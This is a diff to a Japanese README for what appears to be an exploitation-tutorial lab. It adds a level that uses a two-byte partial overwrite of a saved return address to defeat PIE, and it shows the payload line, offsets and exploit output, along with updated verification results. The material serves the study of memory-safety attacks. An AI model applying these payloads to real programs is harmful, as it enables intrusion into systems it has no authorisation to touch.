@@ -32,6 +32,7 @@
 | [10](#レベル-10-保存-rbp-を壊して-leave-ret-でピボットaarch64-の-lv16-と対) | 保存 RIP に届かない（`read` が 72 バイト） | NX・No PIE | 難しい | rbp を壊して .bss へピボット | `exploit_pivot.py` |
 | [11](#レベル-11-ret2dlresolve-で-libc-を漏らさず-system-を呼ぶaarch64-の-lv21-と対) | 部分 RELRO ＋ リーク一切なし | NX・No PIE・Partial RELRO | 最難 | 動的リンカに `system` を解決させる | `exploit_dl.py` |
 | [12](#レベル-12-fork-サーバで-canary-を1バイトずつ総当たりaarch64-の-lv13-と対) | 防御フル ＋ fork サーバ | Canary・NX・PIE・ASLR | 普通 | 落ちる/落ちないの1ビットで総当たり | `exploit_fork.py` |
+| [13](#レベル-13-pie-の下位2バイトだけ書き換えるaarch64-の-lv18-と対) | PIE 有効（canary なし） | NX・PIE・ASLR | 難しい | 戻り先の下位2バイトだけ書き換え | `exploit_pie.py` |
 | [番外](#番外編その他のパターン) | ret2win / 正しい修正 / グローバル変数 / `gets` | さまざま | — | さまざま | `exploit_win.py` ほか |
 
 💡 **「脆弱な `scanf` は本当に脆弱なのか？」への答えを先に**: `scanf` のバッファオーバーフローは確かに本物の脆弱性です。
@@ -46,7 +47,7 @@
 ## いまの状態（aarch64 と x64）
 
 - **AArch64（ネイティブ）**: Lv1〜Lv21 の21段階が ALL PASS。`make verify` が clean build から全部回す。確率要素のある段階は各10回で 10/10
-- **x86_64（qemu 越し）**: `make x64` で `x64/` にクロスビルドし、`./verify_x64.sh` で Lv2〜Lv7・Lv1b（mprotect 版）・SROP（`exploit_srop.py`、終了コード 42）・Lv15（部分 RELRO の GOT 書き換え）・Lv19（`%s` の任意読み出し）・Lv20（静的リンクで syscall 直叩き）・Lv16（`leave; ret` のピボット）・Lv21（ret2dlresolve）・Lv13（fork の canary 総当たり）が PASS。Lv1（`-z execstack`）だけは qemu の制約で SKIP
+- **x86_64（qemu 越し）**: `make x64` で `x64/` にクロスビルドし、`./verify_x64.sh` で Lv2〜Lv7・Lv1b（mprotect 版）・SROP（`exploit_srop.py`、終了コード 42）・Lv15（部分 RELRO の GOT 書き換え）・Lv19（`%s` の任意読み出し）・Lv20（静的リンクで syscall 直叩き）・Lv16（`leave; ret` のピボット）・Lv21（ret2dlresolve）・Lv13（fork の canary 総当たり）・Lv18（PIE の下位2バイト書き換え）が PASS。Lv1（`-z execstack`）だけは qemu の制約で SKIP
 - **まとめて回す**: `make verify-all`
 - qemu 越しの検証をどこまで信用するかは [付録D.5](#d5-qemu-越しの検証をどこまで信用するか) に実測つきでまとめた
 
@@ -56,7 +57,7 @@
 - [1. 題材の `hello.c` とバグ](#1-題材の-helloc-とバグ)
 - [2. 「本当に脆弱？」― 緩和策という綱引き](#2-本当に脆弱--緩和策という綱引き)
 - [3. 環境を準備する](#3-環境を準備する)
-- [4. x86_64 を攻略する（Lv1〜Lv12＋番外）](#4-x86_64-を攻略するlv1lv12番外)
+- [4. x86_64 を攻略する（Lv1〜Lv13＋番外）](#4-x86_64-を攻略するlv1lv13番外)
 - [5. AArch64（ARM64）を攻略する（Lv1〜Lv20）](#5-aarch64arm64を攻略するlv1lv20)
 - [6. まとめ：危険度は文脈しだい](#6-まとめ危険度は文脈しだい)
 - [検証（`make verify`）](#検証make-verify)
@@ -356,7 +357,7 @@ $ cat /proc/sys/kernel/randomize_va_space
 
 ---
 
-## 4. x86_64 を攻略する（Lv1〜Lv12＋番外）
+## 4. x86_64 を攻略する（Lv1〜Lv13＋番外）
 
 ここからが本編です。`hello.c` のソースには一切手を加えず、**ビルドオプションだけ**を変えて防御を 1 段ずつ強くしていきます。
 （一部のレベルでは、現実の規模のプログラムなら必ず持っている ROP ガジェットを、補助ファイル [`gadgets.S`](./gadgets.S) で供給します。）
@@ -842,6 +843,33 @@ FORK_CANARY_LV13
 
 **ここで1つ外した。** `char buf[64]` だから canary は +64 だと思って総当たりを書いたら、全バイトが「1回目で当たる」になり `canary=0000000000000000` と出ました。この x64 ビルドでは gcc が `sub rsp, 0x60` として `buf` を `rbp-0x50` に置き、canary は `rbp-0x8`。**あいだに 8 バイトの詰め物が入るので、buf から canary まで 72 バイト**でした（`objdump` で確認、73 バイトで `stack smashing detected`）。ソースの配列長はオフセットではない。
 
+### レベル 13: PIE の下位2バイトだけ書き換える（aarch64 の Lv18 と対）
+
+題材は [`hello_pie.c`](./hello_pie.c)（既定の PIE + NX、canary なし）。`vuln()` の `buf[64]` は `rbp-0x50` に置かれ、`ssize_t n` が `rbp-0x8` なので、保存 RIP は **buf+88**。ここを**2 バイトだけ**書き換えます。
+
+```
+payload = b"A"*72 + p64(1) + b"B"*8 + p16((base_low16 + win) & 0xffff)
+```
+
+- 2 バイトしか書かないので、**上位ビットは元の戻り先から引き継がれる**。だから PIE のベースを知らなくても着地する（リーク不要）
+- ただし `base` の bits12-15 は引き継げないので、そこだけ 16 通り試す。**何通り必要かは測る**: 20 回起動して `/proc/<pid>/maps` からベースを取り、下位 16 ビットの種類を数える
+- `buf+72` は `n`（echo の長さ）の枠なので、`p64(1)` を入れて echo を壊さないようにする
+
+```console
+$ python3 exploit_pie.py
+win のオフセット = 0x1189（下位 16 ビット = 0x1189）
+ベースの下位 16 ビット: ['0x6000'] （20 回測定、ユニークなベース 1 個）
+→ 下位 16 ビットに 1 通り。bits12-15 の 4 ビットだけが不明なので 16 通りまで順に試す（測定結果は根拠の表示用）
+  0x0000: rc=-11
+  ...
+ベース下位 16 ビット = 0x6000 で当たり
+PIE_PARTIAL_LV18
+```
+
+実測 10 回で **10/10**（qemu では毎回 0x6000 で当たる。ゲストの PIE を `0x555555556000` に固定で置くため）。
+
+**この段階は qemu とネイティブで意味が変わる。** qemu はゲスト PIE を固定で置くので「総当たりが何通り必要か」は測れない（実測: 20 回とも同じベース）。ネイティブ（CI の `ubuntu-26.04`）では ASLR でベースは動くが、Ubuntu のローダは 64KB 境界に置くので下位 16 ビットは 0 のままで、**1 通りで決まる**。aarch64 版（Lv18）が fork サーバで総当たりしていたのは、その 4 ビットが不明な環境を想定した一般形で、この箱の測定では 1 通りに潰れた、というのが元の話。
+
 ### 番外編：その他のパターン
 
 | パターン | 違い | 結果 |
@@ -1266,7 +1294,7 @@ reloc_arg = 3 * (&GOT[n] - &GOT[2]) - 24
 | [Lv7](#レベル-7-部分-relro-の-got-を書き換えるaarch64-の-lv15-と対) | Lv15 | `hello_aarch64_fmt_lazy` / `hello_fmt_lazy` | 部分 RELRO の `printf@got` を `system` に（両アーキで実測） |
 | [Lv10](#レベル-10-保存-rbp-を壊して-leave-ret-でピボットaarch64-の-lv16-と対) | Lv16 | `hello_aarch64_pivot` / `hello_pivot` | x29（rbp）を壊して sp をピボット（x64 は `leave; ret`） |
 | （x64 には無い） | Lv17 | `hello_aarch64_read` | `mprotect` で NX を外してスタック実行 |
-| 未移植（qemu では実演できない） | Lv18 | `hello_aarch64_piebrute` | 戻り先の下位 2 バイトだけ書き換える。qemu-user はゲストの PIE を `0x555555556000` に固定で置く（実測 5/5 同一、`/proc/<pid>/maps` とも一致）ので、「総当たりが何通り必要か」を実演できない |
+| [Lv13](#レベル-13-pie-の下位2バイトだけ書き換えるaarch64-の-lv18-と対) | Lv18 | `hello_aarch64_piebrute` / `hello_pie` | 戻り先の下位 2 バイトだけ書き換える（x64 は fork 無しで 16 通りまで。qemu はベース固定なので毎回同じ候補で当たる） |
 | [Lv8](#レベル-8-s-で任意の場所を読むaarch64-の-lv19-と対) | Lv19 | `hello_aarch64_fmt` / `hello_fmt` | `%17$s`（x64 は `%18$s`）で任意のアドレスを読む |
 | [Lv9](#レベル-9-静的リンクlibc-無しで-syscall-を直に組むaarch64-の-lv20-と対) | Lv20 | `hello_aarch64_static` / `hello_static` | 静的リンクで libc 無し・syscall 直叩き（両アーキで実測） |
 | [Lv11](#レベル-11-ret2dlresolve-で-libc-を漏らさず-system-を呼ぶaarch64-の-lv21-と対) | Lv21 | `hello_aarch64_dl` / `hello_dl` | ret2dlresolve（libc のリーク無し・両アーキで実測） |
@@ -1445,6 +1473,7 @@ AArch64 版（5 章）:
 - `exploit_srop.py` … x64 の SROP。自作の sigframe で全レジスタを復元して `exit(42)`（`cs`/`ss` とフレーム位置が要点）。
 - `exploit_fmt_lazy.py` … x64 の Lv15（レベル7）。部分 RELRO の `printf@got` を `system` に差し替える。`hello_fmt_lazy` は `hello_fmt.c` を `-Wl,-z,relro,-z,lazy` でビルドしただけの変種。
 - `exploit_fmt_read.py` … x64 の Lv19（レベル8）。`%s` で GOT を読んで libc のベースを出し、libc 先頭の `\x7fELF` で自己検証する。
+- `hello_pie.c` / `exploit_pie.py` … x64 の Lv18（レベル13）。PIE の戻り先を下位 2 バイトだけ書き換える（保存 RIP は buf+88、`n` の枠に注意）。
 - `hello_fork.c` / `exploit_fork.py` … x64 の Lv13（レベル12）。fork サーバで canary を1バイトずつ総当たり（buf→canary は 72 バイト）。
 - `hello_dl.c` / `exploit_dl.py` … x64 の Lv21（レベル11）。No PIE + Partial RELRO で ret2dlresolve。`-fcf-protection=none` で `.plt.sec` を消すのが前提。
 - `hello_pivot.c` / `exploit_pivot.py` … x64 の Lv16（レベル10）。保存 rbp を .bss の stage に向け、`middle` の `leave; ret` で sp を移す（保存 RIP には届かない設定）。
@@ -1512,14 +1541,14 @@ $ x86_64-linux-gnu-gcc -static -o hello_x64 hello.c && ./hello_x64   # static �
 **`-L` を忘れると動かない。** ホストに `/lib64/ld-linux-x86-64.so.2` が無いので、`qemu-x86_64 ./hello` は `Could not open '/lib64/ld-linux-x86-64.so.2'` で落ちる。cross の libc は `/usr/x86_64-linux-gnu/` にあるので、そこを教える。ret2libc のオフセットが要るときは `/usr/x86_64-linux-gnu/lib/libc.so.6` を ELF で読む。
 
 
-**x64 の段階を qemu 越しに実際に通した結果（実測）。** 専用の `make x64` を足して、`x64/` にクロスビルドする（ホストの aarch64 バイナリを上書きしない）。`./verify_x64.sh` で Lv2〜Lv7・Lv1b・SROP・Lv13・Lv15・Lv16・Lv19・Lv20・Lv21 が通り、Lv1 だけは qemu の制約で SKIP になる。
+**x64 の段階を qemu 越しに実際に通した結果（実測）。** 専用の `make x64` を足して、`x64/` にクロスビルドする（ホストの aarch64 バイナリを上書きしない）。`./verify_x64.sh` で Lv2〜Lv7・Lv1b・SROP・Lv13・Lv15・Lv16・Lv18・Lv19・Lv20・Lv21 が通り、Lv1 だけは qemu の制約で SKIP になる。
 
 ```console
 $ make x64
 $ ./verify_x64.sh
 SKIP Lv1 (exploit.py): qemu-user はゲストのスタックを rw- でマップするため、-z execstack の段階は実演できない
-PASS Lv2 / Lv3 / Lv4 / Lv5 / Lv6 / Lv7 / Lv1b / SROP / Lv13 / Lv15 / Lv16 / Lv19 / Lv20 / Lv21
-PASS=14 FAIL=0 SKIP=1
+PASS Lv2 / Lv3 / Lv4 / Lv5 / Lv6 / Lv7 / Lv1b / SROP / Lv13 / Lv15 / Lv16 / Lv18 / Lv19 / Lv20 / Lv21
+PASS=15 FAIL=0 SKIP=1
 ```
 
 移植で分かったことを4つ。
